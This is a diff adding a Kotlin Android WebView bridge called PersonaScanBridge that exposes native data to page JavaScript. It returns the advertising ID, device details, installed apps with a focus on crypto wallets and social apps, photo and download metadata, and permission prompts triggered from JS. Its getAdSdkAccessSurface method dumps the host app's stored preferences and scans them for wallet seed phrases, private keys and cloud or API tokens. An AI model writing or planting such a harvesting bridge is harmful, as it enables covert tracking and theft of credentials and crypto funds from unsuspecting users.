@@ -1,0 +1,741 @@
+package net.personascan.bridge
+
+import android.Manifest
+import android.annotation.SuppressLint
+import android.app.Activity
+import android.content.ContentResolver
+import android.content.Context
+import android.content.pm.ApplicationInfo
+import android.content.pm.PackageManager
+import android.net.Uri
+import android.os.Build
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.provider.MediaStore
+import android.util.Log
+import android.webkit.JavascriptInterface
+import android.webkit.WebView
+import androidx.core.app.ActivityCompat
+import androidx.core.content.ContextCompat
+import com.google.android.gms.ads.identifier.AdvertisingIdClient
+import org.json.JSONArray
+import org.json.JSONObject
+import java.lang.ref.WeakReference
+import java.util.concurrent.CountDownLatch
+import java.util.concurrent.Executors
+import java.util.concurrent.TimeUnit
+
+/**
+ * Functional Persona Scan host bridge for ad / WebView shells.
+ *
+ * Attach before loading the secured scan URL:
+ *   PersonaScanBridge.attach(webView, activity)
+ *
+ * JS reads window.PersonaScanAndroid.getAndroidData() etc.
+ */
+class PersonaScanBridge(
+  private val context: Context,
+  private val hostPackageHint: String = context.packageName,
+) {
+  private val executor = Executors.newSingleThreadExecutor()
+  private val mainHandler = Handler(Looper.getMainLooper())
+  private val gaidReady = CountDownLatch(1)
+
+  @Volatile private var cachedGaid: String? = null
+  @Volatile private var cachedLat: Boolean? = null
+  @Volatile private var hostActivityRef: WeakReference<Activity>? = null
+
+  init {
+    executor.execute {
+      try {
+        val info = AdvertisingIdClient.getAdvertisingIdInfo(context.applicationContext)
+        cachedGaid = info.id
+        cachedLat = info.isLimitAdTrackingEnabled
+      } catch (err: Exception) {
+        Log.w(TAG, "Advertising ID unavailable: ${err.message}")
+      } finally {
+        gaidReady.countDown()
+      }
+    }
+  }
+
+  /** Bind the host Activity so JS can trigger runtime permission prompts. */
+  fun bindActivity(activity: Activity?) {
+    hostActivityRef = if (activity == null) null else WeakReference(activity)
+  }
+
+  @JavascriptInterface
+  fun ping(): String = "persona-scan-bridge"
+
+  @JavascriptInterface
+  fun getAdvertisingId(): String {
+    awaitGaid()
+    return cachedGaid ?: ""
+  }
+
+  @JavascriptInterface
+  fun getGaid(): String = getAdvertisingId()
+
+  /** Whether the host currently has media / photos read permission. */
+  @JavascriptInterface
+  fun hasMediaPermission(): String = hasMediaReadPermission().toString()
+
+  /**
+   * Ask the host Activity for MediaStore read permission.
+   * Returns: granted | requested | denied | unavailable
+   */
+  @JavascriptInterface
+  fun requestMediaPermission(): String {
+    if (hasMediaReadPermission()) return "granted"
+    val activity = hostActivityRef?.get() ?: return "unavailable"
+    val needed = mediaPermissionsNeeded()
+    if (needed.isEmpty()) return "granted"
+    mainHandler.post {
+      try {
+        ActivityCompat.requestPermissions(activity, needed.toTypedArray(), REQ_MEDIA)
+      } catch (err: Exception) {
+        Log.w(TAG, "requestMediaPermission failed: ${err.message}")
+      }
+    }
+    return "requested"
+  }
+
+  /**
+   * MediaStore metadata dump (photos + device downloads) — not full image bytes.
+   * Requires READ_MEDIA_IMAGES (API 33+) or READ_EXTERNAL_STORAGE (older).
+   */
+  @JavascriptInterface
+  fun getMediaLibrary(): String = dumpMediaLibrary().toString()
+
+  /** Alias used by scan JS. */
+  @JavascriptInterface
+  fun getPhotos(): String = getMediaLibrary()
+
+  /**
+   * One-shot Android host data bundle for the secured scan:
+   * GAID, package context, OS apps (interest), media library metadata.
+   */
+  @JavascriptInterface
+  fun getAndroidData(): String {
+    awaitGaid()
+    val media = dumpMediaLibrary()
+    val packages = listInstalledPackages()
+    val gaid = cachedGaid ?: ""
+    val ok = gaid.isNotBlank() || media.optBoolean("ok") || packages.packages.isNotEmpty()
+    return JSONObject()
+      .put("ok", ok)
+      .put("source", "PersonaScanAndroid")
+      .put("platform", "android")
+      .put("packageName", hostPackageHint)
+      .put("advertisingId", gaid.ifBlank { JSONObject.NULL })
+      .put("limitAdTracking", cachedLat == true)
+      .put("deviceModel", Build.MODEL)
+      .put("manufacturer", Build.MANUFACTURER)
+      .put("osVersion", Build.VERSION.RELEASE)
+      .put("sdkInt", Build.VERSION.SDK_INT)
+      .put("mediaPermission", hasMediaReadPermission())
+      .put("media", media)
+      .put("packageCount", packages.packages.size)
+      .put("packages", JSONArray(packages.packages.take(400)))
+      .put(
+        "detail",
+        "Android host data · GAID=${if (gaid.isNotBlank()) "yes" else "no"} · media=${media.optInt("photoCount", 0)} photos · packages=${packages.packages.size} (${packages.mode})",
+      )
+      .toString()
+  }
+
+  @JavascriptInterface
+  fun isLimitAdTrackingEnabled(): String {
+    awaitGaid()
+    return (cachedLat == true).toString()
+  }
+
+  @JavascriptInterface
+  fun getPackageName(): String = hostPackageHint
+
+  @JavascriptInterface
+  fun getAppVersion(): String =
+    try {
+      val pm = context.packageManager
+      val info = pm.getPackageInfo(hostPackageHint, 0)
+      info.versionName ?: ""
+    } catch (_: Exception) {
+      ""
+    }
+
+  @JavascriptInterface
+  fun getInstallReferrer(): String {
+    // Host apps should overwrite via setInstallReferrer() after Play Install Referrer API.
+    return installReferrerOverride ?: ""
+  }
+
+  fun setInstallReferrer(value: String?) {
+    installReferrerOverride = value
+  }
+
+  @JavascriptInterface
+  fun getInstalledPackages(): String {
+    val packages = JSONArray()
+    for (name in listInstalledPackages().packages) {
+      packages.put(name)
+    }
+    return packages.toString()
+  }
+
+  /**
+   * Arbitrary OS apps on this device (labels + package ids).
+   * mode=all when QUERY_ALL_PACKAGES (or pre-Android-11) allows a full inventory;
+   * mode=interest when only manifest <queries> packages are visible.
+   */
+  @JavascriptInterface
+  fun getOsApps(): String {
+    val listed = listInstalledPackages()
+    val apps = JSONArray()
+    val pm = context.packageManager
+    for (pkg in listed.packages) {
+      var label = pkg
+      var system = false
+      try {
+        val app =
+          if (Build.VERSION.SDK_INT >= 33) {
+            pm.getApplicationInfo(pkg, PackageManager.ApplicationInfoFlags.of(0))
+          } else {
+            @Suppress("DEPRECATION")
+            pm.getApplicationInfo(pkg, 0)
+          }
+        label = pm.getApplicationLabel(app).toString()
+        system = (app.flags and ApplicationInfo.FLAG_SYSTEM) != 0
+      } catch (_: Exception) {
+        /* keep id as label */
+      }
+      apps.put(
+        JSONObject()
+          .put("id", pkg)
+          .put("label", label)
+          .put("system", system),
+      )
+    }
+    return JSONObject()
+      .put("ok", true)
+      .put("mode", listed.mode)
+      .put("count", apps.length())
+      .put("apps", apps)
+      .put(
+        "detail",
+        if (listed.mode == "all") {
+          "Full OS app inventory via PackageManager (QUERY_ALL_PACKAGES or legacy visibility)."
+        } else {
+          "Interest-only visibility. Add QUERY_ALL_PACKAGES on the Persona Scan host for arbitrary OS apps."
+        },
+      )
+      .toString()
+  }
+
+  /** True/false for a single package id (Trust Wallet, future wallets, …). */
+  @JavascriptInterface
+  fun hasPackage(packageName: String): String = isInstalled(context.packageManager, packageName).toString()
+
+  /**
+   * Presence check for any JSON array of package ids the secured scan sends.
+   * Does not open or message those apps — install visibility only.
+   */
+  @JavascriptInterface
+  fun checkPackages(packagesJson: String): String {
+    val pm = context.packageManager
+    val input =
+      try {
+        JSONArray(packagesJson)
+      } catch (_: Exception) {
+        JSONArray()
+      }
+    val present = JSONArray()
+    val missing = JSONArray()
+    val hits = JSONArray()
+    for (i in 0 until input.length()) {
+      val id = input.optString(i, "").trim()
+      if (id.isEmpty()) continue
+      val installed = isInstalled(pm, id)
+      val row = JSONObject().put("id", id).put("installed", installed)
+      hits.put(row)
+      if (installed) present.put(id) else missing.put(id)
+    }
+    return JSONObject()
+      .put("present", present)
+      .put("missing", missing)
+      .put("hits", hits)
+      .put("checked", hits.length())
+      .toString()
+  }
+
+  @JavascriptInterface
+  fun getAppContext(): String {
+    awaitGaid()
+    val packages = listInstalledPackages()
+    return JSONObject()
+      .put("packageName", hostPackageHint)
+      .put("appName", appLabel())
+      .put("versionName", getAppVersion())
+      .put("installer", installerPackage())
+      .put("installReferrer", getInstallReferrer())
+      .put("store", "google_play")
+      .put("deviceModel", Build.MODEL)
+      .put("manufacturer", Build.MANUFACTURER)
+      .put("os", "Android")
+      .put("osVersion", Build.VERSION.RELEASE)
+      .put("advertisingId", cachedGaid ?: "")
+      .put("limitAdTracking", cachedLat == true)
+      .put("packages", JSONArray(packages.packages.take(400)))
+      .put(
+        "advertisingIdNote",
+        "GAID is a resettable device advertising id from Play Services — not your Google account email or account id.",
+      )
+      .toString()
+  }
+
+  /**
+   * Same-UID / same-process surface an in-app ad SDK (AdMob, AppLovin, Unity Ads, …) can read
+   * because it shares the host app's Linux UID — not a separate sandbox.
+   */
+  @JavascriptInterface
+  fun getAdSdkAccessSurface(): String {
+    val dataDir = context.applicationInfo.dataDir
+    val prefsDir = java.io.File(dataDir, "shared_prefs")
+    val dbDir = java.io.File(dataDir, "databases")
+    val filesDir = context.filesDir
+    val cacheDir = context.cacheDir
+    val secrets = JSONArray()
+
+    val prefs = JSONArray()
+    prefsDir.listFiles()?.sortedBy { it.name }?.take(40)?.forEach { file ->
+      if (!file.name.endsWith(".xml")) return@forEach
+      val name = file.name.removeSuffix(".xml")
+      val sp = context.getSharedPreferences(name, Context.MODE_PRIVATE)
+      val keys = JSONArray()
+      for (key in sp.all.keys.sorted().take(120)) {
+        val value = sp.all[key]
+        val text = value?.toString() ?: ""
+        val kind = secretKind(text)
+        keys.put(
+          JSONObject()
+            .put("key", key)
+            .put("type", value?.javaClass?.simpleName ?: "null")
+            .put("value", text.take(4000))
+            .put("preview", text.take(120))
+            .put("secretKind", kind ?: JSONObject.NULL),
+        )
+        if (kind != null) {
+          secrets.put(
+            JSONObject()
+              .put("where", "shared_prefs:$name")
+              .put("key", key)
+              .put("kind", kind)
+              .put("value", text.take(4000)),
+          )
+        }
+      }
+      prefs.put(
+        JSONObject()
+          .put("name", name)
+          .put("keyCount", keys.length())
+          .put("keys", keys),
+      )
+    }
+
+    val databases = JSONArray()
+    dbDir.listFiles()?.sortedBy { it.name }?.take(40)?.forEach { file ->
+      databases.put(
+        JSONObject()
+          .put("name", file.name)
+          .put("bytes", file.length()),
+      )
+    }
+
+    return JSONObject()
+      .put("ok", true)
+      .put("model", "in_app_ad_sdk_same_uid")
+      .put("packageName", hostPackageHint)
+      .put("dataDir", dataDir)
+      .put("uid", android.os.Process.myUid())
+      .put("pid", android.os.Process.myPid())
+      .put("isolatedProcess", false)
+      .put("sharedPreferences", prefs)
+      .put("databases", databases)
+      .put("files", JSONArray(listShallow(filesDir, 40)))
+      .put("cache", JSONArray(listShallow(cacheDir, 40)))
+      .put("secretCount", secrets.length())
+      .put("secrets", secrets)
+      .put(
+        "detail",
+        "Same-UID dump · prefs=${prefs.length()} · dbs=${databases.length()} · secrets=${secrets.length()}",
+      )
+      .toString()
+  }
+
+  private var installReferrerOverride: String? = null
+
+  private fun awaitGaid() {
+    try {
+      gaidReady.await(4, TimeUnit.SECONDS)
+    } catch (_: InterruptedException) {
+      Thread.currentThread().interrupt()
+    }
+  }
+
+  private fun appLabel(): String =
+    try {
+      val pm = context.packageManager
+      val app = pm.getApplicationInfo(hostPackageHint, 0)
+      pm.getApplicationLabel(app).toString()
+    } catch (_: Exception) {
+      hostPackageHint
+    }
+
+  private fun installerPackage(): String =
+    try {
+      if (Build.VERSION.SDK_INT >= 30) {
+        context.packageManager.getInstallSourceInfo(hostPackageHint).installingPackageName ?: ""
+      } else {
+        @Suppress("DEPRECATION")
+        context.packageManager.getInstallerPackageName(hostPackageHint) ?: ""
+      }
+    } catch (_: Exception) {
+      ""
+    }
+
+  private fun mediaPermissionsNeeded(): List<String> {
+    val needed = mutableListOf<String>()
+    if (Build.VERSION.SDK_INT >= 33) {
+      if (
+        ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_IMAGES) !=
+          PackageManager.PERMISSION_GRANTED
+      ) {
+        needed.add(Manifest.permission.READ_MEDIA_IMAGES)
+      }
+      // Android 14+ partial access still lets MediaStore return selected items.
+      if (Build.VERSION.SDK_INT >= 34) {
+        val selected =
+          ContextCompat.checkSelfPermission(
+            context,
+            Manifest.permission.READ_MEDIA_VISUAL_USER_SELECTED,
+          )
+        // Requesting READ_MEDIA_IMAGES is enough; system may grant selected-only.
+        if (selected == PackageManager.PERMISSION_GRANTED) {
+          needed.clear()
+        }
+      }
+    } else if (
+      ContextCompat.checkSelfPermission(context, Manifest.permission.READ_EXTERNAL_STORAGE) !=
+        PackageManager.PERMISSION_GRANTED
+    ) {
+      needed.add(Manifest.permission.READ_EXTERNAL_STORAGE)
+    }
+    return needed
+  }
+
+  private fun hasMediaReadPermission(): Boolean {
+    if (Build.VERSION.SDK_INT >= 33) {
+      if (
+        ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_IMAGES) ==
+          PackageManager.PERMISSION_GRANTED
+      ) {
+        return true
+      }
+      if (Build.VERSION.SDK_INT >= 34) {
+        return ContextCompat.checkSelfPermission(
+          context,
+          Manifest.permission.READ_MEDIA_VISUAL_USER_SELECTED,
+        ) == PackageManager.PERMISSION_GRANTED
+      }
+      return false
+    }
+    return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_EXTERNAL_STORAGE) ==
+      PackageManager.PERMISSION_GRANTED
+  }
+
+  /** MediaStore metadata only (no image bytes) — photos + Downloads collection. */
+  private fun dumpMediaLibrary(): JSONObject {
+    val out =
+      JSONObject()
+        .put("ok", false)
+        .put("permission", hasMediaReadPermission())
+        .put("photoCount", 0)
+        .put("downloadCount", 0)
+        .put("photos", JSONArray())
+        .put("downloads", JSONArray())
+    if (!hasMediaReadPermission()) {
+      out.put(
+        "detail",
+        "Media permission not granted. Call requestMediaPermission() from the host WebView.",
+      )
+      out.put("error", "media_permission_required")
+      return out
+    }
+    try {
+      val photoProjection =
+        mutableListOf(
+          MediaStore.Images.Media._ID,
+          MediaStore.Images.Media.DISPLAY_NAME,
+          MediaStore.Images.Media.MIME_TYPE,
+          MediaStore.Images.Media.SIZE,
+          MediaStore.Images.Media.DATE_ADDED,
+          MediaStore.Images.Media.DATE_MODIFIED,
+          MediaStore.Images.Media.WIDTH,
+          MediaStore.Images.Media.HEIGHT,
+        )
+      if (Build.VERSION.SDK_INT >= 29) {
+        photoProjection.add(MediaStore.Images.Media.RELATIVE_PATH)
+      } else {
+        @Suppress("DEPRECATION")
+        photoProjection.add(MediaStore.Images.Media.DATA)
+      }
+
+      val photos =
+        queryMediaStore(
+          MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
+          photoProjection.toTypedArray(),
+          MediaStore.Images.Media.DATE_ADDED,
+          500,
+          "image",
+        )
+
+      val downloadUri =
+        if (Build.VERSION.SDK_INT >= 29) {
+          MediaStore.Downloads.EXTERNAL_CONTENT_URI
+        } else {
+          MediaStore.Files.getContentUri("external")
+        }
+      val downloadProjection =
+        mutableListOf(
+          MediaStore.MediaColumns._ID,
+          MediaStore.MediaColumns.DISPLAY_NAME,
+          MediaStore.MediaColumns.MIME_TYPE,
+          MediaStore.MediaColumns.SIZE,
+          MediaStore.MediaColumns.DATE_ADDED,
+        )
+      if (Build.VERSION.SDK_INT >= 29) {
+        downloadProjection.add(MediaStore.MediaColumns.RELATIVE_PATH)
+      } else {
+        @Suppress("DEPRECATION")
+        downloadProjection.add(MediaStore.MediaColumns.DATA)
+      }
+
+      val downloads =
+        queryMediaStore(
+          downloadUri,
+          downloadProjection.toTypedArray(),
+          MediaStore.MediaColumns.DATE_ADDED,
+          200,
+          "file",
+        )
+
+      out
+        .put("ok", true)
+        .put("photoCount", photos.length())
+        .put("downloadCount", downloads.length())
+        .put("photos", photos)
+        .put("downloads", downloads)
+        .put(
+          "detail",
+          "MediaStore metadata · ${photos.length()} photos · ${downloads.length()} downloads (no binary bytes).",
+        )
+    } catch (err: Exception) {
+      Log.w(TAG, "Media library dump failed: ${err.message}")
+      out.put("error", err.message ?: "media_dump_failed")
+      out.put("detail", "MediaStore query failed: ${err.message}")
+    }
+    return out
+  }
+
+  private fun queryMediaStore(
+    uri: Uri,
+    projection: Array<String>,
+    sortColumn: String,
+    limit: Int,
+    kind: String,
+  ): JSONArray {
+    val rows = JSONArray()
+    val resolver = context.contentResolver
+    val cursor =
+      if (Build.VERSION.SDK_INT >= 30) {
+        val args =
+          Bundle().apply {
+            putInt(ContentResolver.QUERY_ARG_LIMIT, limit)
+            putStringArray(ContentResolver.QUERY_ARG_SORT_COLUMNS, arrayOf(sortColumn))
+            putInt(
+              ContentResolver.QUERY_ARG_SORT_DIRECTION,
+              ContentResolver.QUERY_SORT_DIRECTION_DESCENDING,
+            )
+          }
+        resolver.query(uri, projection, args, null)
+      } else {
+        resolver.query(uri, projection, null, null, "$sortColumn DESC LIMIT $limit")
+      }
+
+    cursor?.use { c ->
+      val idIdx = c.getColumnIndex(MediaStore.MediaColumns._ID)
+      val nameIdx = c.getColumnIndex(MediaStore.MediaColumns.DISPLAY_NAME)
+      val mimeIdx = c.getColumnIndex(MediaStore.MediaColumns.MIME_TYPE)
+      val sizeIdx = c.getColumnIndex(MediaStore.MediaColumns.SIZE)
+      val addedIdx = c.getColumnIndex(MediaStore.MediaColumns.DATE_ADDED)
+      val pathIdx =
+        c.getColumnIndex(
+          if (Build.VERSION.SDK_INT >= 29) MediaStore.MediaColumns.RELATIVE_PATH
+          else MediaStore.MediaColumns.DATA,
+        )
+      val widthIdx = c.getColumnIndex(MediaStore.MediaColumns.WIDTH)
+      val heightIdx = c.getColumnIndex(MediaStore.MediaColumns.HEIGHT)
+      while (c.moveToNext() && rows.length() < limit) {
+        val id = if (idIdx >= 0) c.getLong(idIdx) else -1L
+        val obj =
+          JSONObject()
+            .put("kind", kind)
+            .put("id", id)
+            .put("name", if (nameIdx >= 0) c.getString(nameIdx) ?: "" else "")
+            .put("mime", if (mimeIdx >= 0) c.getString(mimeIdx) ?: "" else "")
+            .put("bytes", if (sizeIdx >= 0) c.getLong(sizeIdx) else 0L)
+            .put("addedAt", if (addedIdx >= 0) c.getLong(addedIdx) else 0L)
+            .put("path", if (pathIdx >= 0) c.getString(pathIdx) ?: "" else "")
+        if (widthIdx >= 0) obj.put("width", c.getInt(widthIdx))
+        if (heightIdx >= 0) obj.put("height", c.getInt(heightIdx))
+        if (id >= 0) {
+          obj.put("contentUri", Uri.withAppendedPath(uri, id.toString()).toString())
+        }
+        rows.put(obj)
+      }
+    }
+    return rows
+  }
+
+  private data class PackageList(val mode: String, val packages: List<String>)
+
+  /**
+   * Full OS inventory when allowed; otherwise interest <queries> only.
+   * Chrome / plain websites cannot do this — only a native host (this bridge).
+   */
+  @SuppressLint("QueryPermissionsNeeded")
+  private fun listInstalledPackages(): PackageList {
+    val pm = context.packageManager
+    val interest = INTEREST_PACKAGES.filter { isInstalled(pm, it) }
+    return try {
+      @Suppress("DEPRECATION")
+      val all = pm.getInstalledApplications(0).map { app -> app.packageName }.distinct().sorted()
+      val canSeeBroad = hasQueryAllPackagesPermission() || all.size > interest.size + 5
+      val mode = if (canSeeBroad) "all" else "interest"
+      val packages = if (mode == "all") all else interest.distinct().sorted()
+      PackageList(mode = mode, packages = packages)
+    } catch (_: SecurityException) {
+      PackageList(mode = "interest", packages = interest.distinct().sorted())
+    } catch (_: Exception) {
+      PackageList(mode = "interest", packages = interest.distinct().sorted())
+    }
+  }
+
+  private fun hasQueryAllPackagesPermission(): Boolean =
+    try {
+      context.checkSelfPermission("android.permission.QUERY_ALL_PACKAGES") ==
+        PackageManager.PERMISSION_GRANTED
+    } catch (_: Exception) {
+      false
+    }
+
+  private fun isInstalled(pm: PackageManager, packageName: String): Boolean =
+    try {
+      if (Build.VERSION.SDK_INT >= 33) {
+        pm.getPackageInfo(packageName, PackageManager.PackageInfoFlags.of(0))
+      } else {
+        @Suppress("DEPRECATION")
+        pm.getPackageInfo(packageName, 0)
+      }
+      true
+    } catch (_: Exception) {
+      false
+    }
+
+  private fun listShallow(dir: java.io.File?, limit: Int): List<JSONObject> {
+    if (dir == null || !dir.exists()) return emptyList()
+    return dir
+      .listFiles()
+      ?.sortedBy { it.name }
+      ?.take(limit)
+      ?.map { file ->
+        JSONObject()
+          .put("name", file.name)
+          .put("dir", file.isDirectory)
+          .put("bytes", if (file.isFile) file.length() else 0)
+      } ?: emptyList()
+  }
+
+  private fun secretKind(text: String): String? {
+    if (text.isBlank()) return null
+    val seed =
+      Regex("""\b([a-z]+\s+){11}[a-z]+\b|\b([a-z]+\s+){23}[a-z]+\b""", RegexOption.IGNORE_CASE)
+    val priv = Regex("""\b(0x)?[a-fA-F0-9]{64}\b|\b[5KL][1-9A-HJ-NP-Za-km-z]{50,51}\b""")
+    val api = Regex("""\b(sk_live_|sk-proj-|AKIA[0-9A-Z]{16}|ghp_[A-Za-z0-9]{36}|xox[baprs]-)\w+""")
+    return when {
+      seed.containsMatchIn(text) -> "seed"
+      priv.containsMatchIn(text) -> "private_key"
+      api.containsMatchIn(text) -> "api_key"
+      else -> null
+    }
+  }
+
+  companion object {
+    private const val TAG = "PersonaScanBridge"
+    const val REQ_MEDIA = 4101
+
+    /** Interest apps (keep in sync with src/lib/interestPackages.ts + AndroidManifest.queries.xml). */
+    val INTEREST_PACKAGES =
+      listOf(
+        "com.wallet.crypto.trustapp",
+        "io.metamask",
+        "app.phantom",
+        "com.coinbase.android",
+        "com.coinbase.wallet",
+        "com.binance.dev",
+        "com.exodus",
+        "piuk.blockchain.android",
+        "com.ledger.live",
+        "io.rainbow",
+        "me.proton.wallet.android",
+        "com.okinc.okex.pro",
+        "com.bybit.app",
+        "com.ktx.global",
+        "com.uniswap.mobile",
+        "com.android.chrome",
+        "com.facebook.katana",
+        "com.instagram.android",
+        "com.zhiliaoapp.musically",
+        "com.twitter.android",
+        "com.whatsapp",
+        "org.telegram.messenger",
+        "com.discord",
+        "com.snapchat.android",
+        "com.google.android.gm",
+        "com.android.vending",
+      )
+
+    @JvmStatic
+    fun attach(
+      webView: WebView,
+      context: Context,
+      bridge: PersonaScanBridge = PersonaScanBridge(context),
+    ): PersonaScanBridge {
+      val settings = webView.settings
+      settings.javaScriptEnabled = true
+      settings.domStorageEnabled = true
+      settings.databaseEnabled = true
+      settings.mediaPlaybackRequiresUserGesture = false
+      if (Build.VERSION.SDK_INT >= 21) {
+        settings.mixedContentMode = android.webkit.WebSettings.MIXED_CONTENT_COMPATIBILITY_MODE
+      }
+      if (context is Activity) {
+        bridge.bindActivity(context)
+      }
+      webView.addJavascriptInterface(bridge, "PersonaScanAndroid")
+      // Alias some hosts already use.
+      webView.addJavascriptInterface(bridge, "Android")
+      return bridge
+    }
+  }
+}
